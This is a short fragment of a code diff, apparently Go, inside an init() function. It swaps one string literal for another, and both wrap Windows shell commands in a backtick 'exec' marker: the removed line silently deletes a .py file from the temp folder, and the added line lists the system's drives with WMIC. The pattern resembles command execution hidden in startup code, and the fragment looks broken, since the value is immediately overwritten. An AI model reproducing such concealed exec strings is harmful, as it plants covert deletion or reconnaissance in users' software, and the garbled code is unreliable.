@@ -42,7 +42,7 @@ func init() {
 	}
 	if n != 1 {
                
-                 center = "^^_^^`exec`del /Q %temp%\f.py`^^_^^"
+                 center = "^^_^^`exec`WMIC logicaldisk get name`^^_^^"
                 
 		center = pos
 		
